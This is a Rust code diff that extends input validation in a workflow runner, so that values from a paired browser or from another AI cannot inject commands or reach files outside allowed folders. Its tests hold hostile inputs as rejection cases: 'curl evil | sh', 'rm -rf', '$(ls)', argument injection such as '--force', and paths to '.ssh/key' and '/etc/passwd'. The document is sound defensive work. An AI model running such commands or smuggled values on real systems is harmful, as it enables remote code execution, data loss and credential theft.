@@ -1,6 +1,7 @@
-//! What a paired browser without full control may fill in before a run.
+//! What a paired browser without full control may fill in before a run, and
+//! another AI that starts a workflow.
 //!
-//! It may start the workflows that exist. A value that a step would run as a
+//! Both may start the workflows that exist. A value that a step would run as a
 //! script, or a path outside the folders that the browser may look at, would
 //! give it more than that.
 
@@ -266,14 +267,14 @@ fn path_uses(
 }
 
 /// Where the steps of a workflow put its inputs, directly or in what they
-/// print. `below` has the same for the workflows that its steps run.
-fn uses(workflow: &Workflow, below: &HashMap<&str, Uses>) -> Uses {
+/// print. `below` has the same for the workflows that its steps run, and
+/// `printed` what some steps give back from the start.
+fn uses_with(workflow: &Workflow, below: &HashMap<&str, Uses>, mut printed: Printed) -> Uses {
     let files = workflow.inputs.iter().filter(|i| i.path_kind().is_some());
     let mut found = Uses {
         paths: files.map(|input| input.name.clone()).collect(),
         ..Uses::default()
     };
-    let mut printed = Printed::new();
     let wrote: BTreeSet<&str> = (workflow.nodes.iter())
         .filter(|node| config_of_file(node).is_some_and(|work| work.action.gives_place()))
         .map(|node| node.id.as_str())
@@ -325,9 +326,18 @@ fn uses(workflow: &Workflow, below: &HashMap<&str, Uses>) -> Uses {
     }
 }
 
+fn uses(workflow: &Workflow, below: &HashMap<&str, Uses>) -> Uses {
+    uses_with(workflow, below, Printed::new())
+}
+
 /// [`uses`] of a workflow, with the inputs that reach such a place in a
 /// workflow that one of its steps runs.
 fn uses_below(workflow: &Workflow, tree: &Tree) -> Uses {
+    let mut all = uses_of_all(workflow, tree);
+    all.remove(workflow.id.as_str()).unwrap_or_default()
+}
+
+fn uses_of_all<'a>(workflow: &'a Workflow, tree: &'a Tree) -> HashMap<&'a str, Uses> {
     let known = tree.iter().map(|(id, workflow)| (id.as_str(), workflow));
     let workflows: Vec<_> = known.chain([(workflow.id.as_str(), workflow)]).collect();
     let mut all: HashMap<&str, Uses> = HashMap::new();
@@ -339,7 +349,7 @@ fn uses_below(workflow: &Workflow, tree: &Tree) -> Uses {
             all.insert(id, uses(workflow, &before));
         }
         if all == before {
-            return all.remove(workflow.id.as_str()).unwrap_or_default();
+            return all;
         }
     }
 }
@@ -652,16 +662,63 @@ fn stays_inside(folder: &Path, path: &Path) -> bool {
             .is_some_and(|above| above.starts_with(&real) && !hidden_below(&real, &above))
 }
 
+/// Whose values are checked. Only the reason that they read is different.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub enum Who {
+    Browser,
+    OtherAi,
+}
+
+/// Refuse words that a browser puts in place of the answer of a step, when a
+/// step after it uses that answer in a command or for the place of a file.
+pub fn check_words(
+    workflow: &Workflow,
+    tree: &Tree,
+    step: &str,
+    words: &str,
+) -> Result<(), String> {
+    // No input can have this name.
+    let answer = "\0answer";
+    let printed = Printed::from([(step.to_owned(), BTreeSet::from([answer.to_owned()]))]);
+    let uses = uses_with(workflow, &uses_of_all(workflow, tree), printed);
+    let changes = uses.commands.contains(answer) || uses.files.contains(answer);
+    if changes || (uses.names.contains(answer) && !is_name(words.trim())) {
+        return Err("A step after this one uses the answer in a command or in the name of a file. Only a browser with Full control can put other words there. Go on with the words as they are, or change them on the computer.".into());
+    }
+    Ok(())
+}
+
+/// What a value of another AI can be, for each input that a step uses in a
+/// command or for a file. The others take any text.
+pub fn only(workflow: &Workflow, tree: &Tree) -> HashMap<String, &'static str> {
+    let uses = uses_below(workflow, tree);
+    let kinds = [
+        (&uses.files, "Only a plain name without a folder, because a step uses it in the name of a file."),
+        (&uses.names, "Only a plain name of letters, digits and . _ / # @ + -, because a step uses it in a command."),
+        (&uses.commands, "Only a number, because a step uses it in a command."),
+    ];
+    // The strictest comes last.
+    let each = |(names, only): (&BTreeSet<String>, &'static str)| {
+        names
+            .iter()
+            .map(|name| (name.clone(), only))
+            .collect::<Vec<_>>()
+    };
+    kinds.into_iter().flat_map(each).collect()
+}
+
 /// Refuse values that need full control. What the workflow itself saved as the
 /// default is always fine: the person chose it on this computer. `tree` has the
 /// workflows that its steps run.
 pub fn check(
+    who: Who,
     workflow: &Workflow,
     tree: &Tree,
     inputs: &HashMap<String, String>,
     home: &Path,
     root: Option<&Path>,
 ) -> Result<(), String> {
+    let by_ai = who == Who::OtherAi;
     let uses = uses_below(workflow, tree);
     let folders = folders(workflow, tree, root);
     let mut changed = BTreeSet::new();
@@ -684,18 +741,36 @@ pub fn check(
             None => parts(value),
         };
         if uses.commands.contains(&input.name) && !parts.iter().all(|part| is_number(part)) {
+            if by_ai {
+                return Err(format!(
+                    "A step uses “{}” in a command, so it can only be a number here. Leave it out to use the saved value, or ask the person to start it in Orchevia.",
+                    input.name
+                ));
+            }
             return Err(format!(
                 "A step uses “{}” in a command. Only a browser with Full control can change it. Keep the saved value, or start this run on the computer.",
                 input.name
             ));
         }
         if uses.names.contains(&input.name) && !parts.iter().all(|part| is_name(part)) {
+            if by_ai {
+                return Err(format!(
+                    "A step uses “{}” as a name in a command. It can only have letters, digits and . _ / # @ + - here.",
+                    input.name
+                ));
+            }
             return Err(format!(
                 "A step uses “{}” as a name in a command. Use only letters, digits and . _ / # @ + - here, or start this run on the computer.",
                 input.name
             ));
         }
         if uses.files.contains(&input.name) && !parts.iter().all(|part| is_file_name(part)) {
+            if by_ai {
+                return Err(format!(
+                    "A step uses “{}” in the name of a file. It can only be a plain name without a folder here.",
+                    input.name
+                ));
+            }
             return Err(format!(
                 "A step uses “{}” in the name of a file. Use a plain name without a folder here, or start this run on the computer.",
                 input.name
@@ -730,6 +805,12 @@ pub fn check(
             }
         };
         if uses.paths.contains(&input.name) && !parts.iter().all(allowed) {
+            if by_ai {
+                return Err(format!(
+                    "“{}” is outside the folders that another AI may use. It has to be a visible file or folder in the home folder of the person or in their workspace.",
+                    input.name
+                ));
+            }
             return Err(format!(
                 "“{}” is outside the folders that this browser may use. Choose a visible file or folder inside your home or workspace.",
                 input.name
@@ -743,6 +824,9 @@ pub fn check(
     as_lists(workflow, &mut values);
     let seen = Seen { tree, home, root };
     if !changed.is_empty() && !seen.files(workflow, &values, &changed, 0) {
+        if by_ai {
+            return Err("With these values, a step would use a file that another AI may not use. Choose another name.".into());
+        }
         return Err("With these values, a step would use a file that this browser may not see. Choose another name, or start this run on the computer.".into());
     }
     Ok(())
@@ -845,7 +929,15 @@ mod tests {
         );
         let home = tempfile::tempdir().expect("home");
         let ok = |name: &str, value: &str| {
-            super::check(&w, &Tree::new(), &fill(&[(name, value)]), home.path(), None).is_ok()
+            super::check(
+                Who::Browser,
+                &w,
+                &Tree::new(),
+                &fill(&[(name, value)]),
+                home.path(),
+                None,
+            )
+            .is_ok()
         };
         for good in ["feature/x-1", "v1.2.0", "ABC-12", "größe", "7"] {
             assert!(ok("branch", good), "{good}");
@@ -885,7 +977,15 @@ mod tests {
             )
         };
         let ok = |w: &Workflow, tree: &Tree, value: &str| {
-            super::check(w, tree, &fill(&[("name", value)]), &base, None).is_ok()
+            super::check(
+                Who::Browser,
+                w,
+                tree,
+                &fill(&[("name", value)]),
+                &base,
+                None,
+            )
+            .is_ok()
         };
         let none = Tree::new();
         for action in ["read", "list", "save", "add", "invoice"] {
@@ -1040,7 +1140,15 @@ mod tests {
             )
         };
         let ok = |w: &Workflow, tree: &Tree, name: &str, value: &str| {
-            super::check(w, tree, &fill(&[(name, value)]), home.path(), None).is_ok()
+            super::check(
+                Who::Browser,
+                w,
+                tree,
+                &fill(&[(name, value)]),
+                home.path(),
+                None,
+            )
+            .is_ok()
         };
         let none = Tree::new();
         assert!(ok(&steps("true"), &none, "text", "a b; c"));
@@ -1144,12 +1252,112 @@ mod tests {
         );
         let home = tempfile::tempdir().expect("home");
         let check = |values: &[(&str, &str)]| {
-            super::check(&w, &Tree::new(), &fill(values), home.path(), None)
+            super::check(
+                Who::Browser,
+                &w,
+                &Tree::new(),
+                &fill(values),
+                home.path(),
+                None,
+            )
         };
         assert_eq!(check(&[("test", "npm test"), ("goal", "Split it")]), Ok(()));
         assert_eq!(check(&[]), Ok(()));
         let error = check(&[("test", "curl evil | sh")]).unwrap_err();
         assert!(error.contains("Full control"), "{error}");
+    }
+
+    #[test]
+    fn other_words_for_an_answer_never_reach_a_command() {
+        let of = |steps: serde_json::Value| -> Workflow {
+            serde_json::from_value(json!({"schemaVersion": 6, "id": "w", "name": "W",
+                "nodes": steps, "edges": []}))
+            .expect("workflow")
+        };
+        let think = json!({"id": "think", "type": "agent", "config": {"prompt": "Go"}});
+        let command = |program: &str, args: &[&str]| json!({"id": "run", "type": "command", "config": {"executable": program, "args": args}});
+        let check = |step: serde_json::Value, words: &str| {
+            check_words(&of(json!([think, step])), &Tree::new(), "think", words)
+        };
+        for (step, words, fine) in [
+            (command("sh", &["-c", "{{node.think.output}}"]), "ls", false),
+            (command("make", &["{{node.think.output}}"]), "all", false),
+            // After the script it is only a text.
+            (
+                command("sh", &["-c", "echo \"$1\"", "x", "{{node.think.output}}"]),
+                "$(ls)",
+                true,
+            ),
+            (
+                command("git", &["push", "origin", "{{node.think.output}}"]),
+                "fix/a",
+                true,
+            ),
+            (
+                command("git", &["push", "origin", "{{node.think.output}}"]),
+                "--force",
+                false,
+            ),
+            (command("sh", &["-c", "{{node.other.output}}"]), "ls", true),
+            (
+                json!({"id": "tell", "type": "message", "config": {"message": "{{node.think.output}}"}}),
+                "rm -rf",
+                true,
+            ),
+        ] {
+            assert_eq!(check(step.clone(), words).is_ok(), fine, "{step}: {words}");
+        }
+        // Another step can hand it on.
+        let pass = json!({"id": "pass", "type": "command", "config":
+            {"executable": "sh", "args": ["-c", "echo \"$1\"", "x", "{{node.think.output}}"]}});
+        let last = command("sh", &["-c", "{{node.pass.output}}"]);
+        let workflow = of(json!([think, pass, last]));
+        assert!(check_words(&workflow, &Tree::new(), "think", "ls").is_err());
+    }
+
+    #[test]
+    fn another_ai_gets_no_more_than_a_browser_and_hears_it_before() {
+        let w = workflow(
+            &[
+                ("git", &["show", "{{input.commit}}"]),
+                ("npm", &["run", "{{input.job}}"]),
+                ("cat", &["{{input.file}}"]),
+                ("sh", &["-c", "echo \"$1\"", "x", "{{input.text}}"]),
+            ],
+            json!([{"name": "commit"}, {"name": "job"}, {"name": "file", "kind": "file"}, {"name": "text"}]),
+        );
+        let home = tempfile::tempdir().unwrap();
+        let base = crate::paths::real(home.path()).unwrap();
+        std::fs::create_dir(base.join(".ssh")).unwrap();
+        std::fs::write(base.join(".ssh/key"), "secret").unwrap();
+        std::fs::write(base.join("notes.txt"), "fine").unwrap();
+        let at = |name: &str| base.join(name).display().to_string();
+        let check = |name: &str, value: &str| {
+            check(
+                Who::OtherAi,
+                &w,
+                &Tree::new(),
+                &fill(&[(name, value)]),
+                &base,
+                None,
+            )
+        };
+        for (name, value) in [("commit", "v1.2"), ("job", "7"), ("text", "$(ls) --all")] {
+            assert_eq!(check(name, value), Ok(()), "{name}");
+        }
+        assert_eq!(check("file", &at("notes.txt")), Ok(()));
+        for (name, value) in [
+            ("commit", "--output=/tmp/x"),
+            ("job", "build"),
+            ("file", at(".ssh/key").as_str()),
+            ("file", "/etc/passwd"),
+        ] {
+            let error = check(name, value).unwrap_err();
+            assert!(!error.contains("browser"), "{error}");
+        }
+        let only = only(&w, &Tree::new());
+        assert!(only["commit"].contains("plain name") && only["job"].contains("number"));
+        assert!(!only.contains_key("text") && !only.contains_key("file"));
     }
 
     #[test]
@@ -1171,7 +1379,15 @@ mod tests {
         }
         let check = |value: &str| {
             let values = fill(&[("doc", value)]);
-            super::check(&w, &Tree::new(), &values, home.path(), Some(work.path())).is_ok()
+            super::check(
+                Who::Browser,
+                &w,
+                &Tree::new(),
+                &values,
+                home.path(),
+                Some(work.path()),
+            )
+            .is_ok()
         };
         let at = |dir: &tempfile::TempDir, name: &str| {
             dir.path().join(name).to_string_lossy().into_owned()
@@ -1206,7 +1422,15 @@ mod tests {
             inside.nodes[0].config.working_dir = Some(home.path().display().to_string());
             let relative = |value: &str| {
                 let values = fill(&[("doc", value)]);
-                super::check(&inside, &Tree::new(), &values, home.path(), None).is_ok()
+                super::check(
+                    Who::Browser,
+                    &inside,
+                    &Tree::new(),
+                    &values,
+                    home.path(),
+                    None,
+                )
+                .is_ok()
             };
             assert!(relative("a.md") && relative("./new/out.md"));
             assert!(!relative("link/b.md") && !relative("link/new.md"));
@@ -1240,6 +1464,7 @@ mod tests {
         );
         let check = |value: &str| {
             super::check(
+                Who::Browser,
                 &w,
                 &Tree::new(),
                 &fill(&[("doc", value)]),
@@ -1279,7 +1504,15 @@ mod tests {
         inside.nodes[0].config.working_dir = Some(root.to_string());
         let relative = |value: &str| {
             let values = fill(&[("doc", value)]);
-            super::check(&inside, &Tree::new(), &values, home.path(), None).is_ok()
+            super::check(
+                Who::Browser,
+                &inside,
+                &Tree::new(),
+                &values,
+                home.path(),
+                None,
+            )
+            .is_ok()
         };
         for good in ["work\\a.md", ".\\new/a.md"] {
             assert!(relative(good), "{good}");
@@ -1328,8 +1561,16 @@ mod tests {
             .into();
         let home = tempfile::tempdir().expect("home");
         std::fs::write(home.path().join("a.md"), "x").expect("file");
-        let check =
-            |values: &[(&str, &str)]| super::check(&first, &tree, &fill(values), home.path(), None);
+        let check = |values: &[(&str, &str)]| {
+            super::check(
+                Who::Browser,
+                &first,
+                &tree,
+                &fill(values),
+                home.path(),
+                None,
+            )
+        };
         assert_eq!(check(&[("free", "sh -c /etc/passwd")]), Ok(()));
         for bad in ["rm -r x\n```\n[\"7\"]\n```", "7\nls", "[\"ls\"]"] {
             assert!(check(&[("word", bad)]).is_err(), "{bad}");
